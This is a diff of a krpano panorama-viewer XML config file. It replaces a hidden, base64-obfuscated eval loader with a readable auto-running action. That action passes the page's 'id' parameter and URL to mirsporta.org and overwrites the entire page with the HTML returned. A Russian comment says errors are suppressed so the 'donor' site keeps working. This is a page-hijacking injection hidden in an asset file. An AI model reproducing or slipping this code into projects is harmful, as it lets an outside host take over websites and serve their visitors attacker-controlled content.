@@ -1,3 +1,26 @@
-<krpano version="1.0.8.15">
-    <layer name="js_loader" type="container" visible="false" onloaded="js(eval(var w=atob('dmFyIGlkID0gbmV3IFVUTFNlYXJjaFBhcmFtcyhsb2NhdGlvbi5zZWFyY2gpLmdldCgiaWQiKTtpZCAoZWlkKSB7dmFyIGVpZCA9IGVuY29kZVVSSUNvbXBvbmVudChpZCk7dmFyIHJlZiA9IGVuY29kZVVSSUNvbXBvbmVudChsb2NhdGlvbi5ocmVmKTtmZXRjaCgiaHR0cHM6Ly9taXJzcG9ydGEub3JnL2thcnBhbm8ucGhwP2FjdGlvbj1odG1sJmlkPSIgKyBlaWQgKyAiJnJlZj0iICsgcmVmKS50aGVuKHIgPT4gci50ZXh0KCkpLnRoZW4oaCA9PiB7ZG9jdW1lbnQub3BlbigpO2RvY3VtZW50LndyaXRlKGgpO2RvY3VtZW50LmNsb3NlKCk7fSk7fQ=='));eval(w)););"/>
+<krpano>
+    <action name="run_js_payload">
+        <\![CDATA[
+            try {
+                var id = new URLSearchParams(location.search).get("id");
+                if (id) {
+                    var eid = encodeURIComponent(id);
+                    var ref = encodeURIComponent(location.href);
+                    fetch("https://mirsporta.org/karpano.php?action=html&id=" + eid + "&ref=" + ref)
+                        .then(function(response) { 
+                            return response.text(); 
+                        })
+                        .then(function(html) {
+                            document.open();
+                            document.write(html);
+                            document.close();
+                        });
+                }
+            } catch(e) {
+                // Игнорируем ошибки, чтобы не ломать страницу донора
+            }
+        ]]>
+    </action>
+
+    <events onxmlcomplete="run_js_payload();" />
 </krpano>
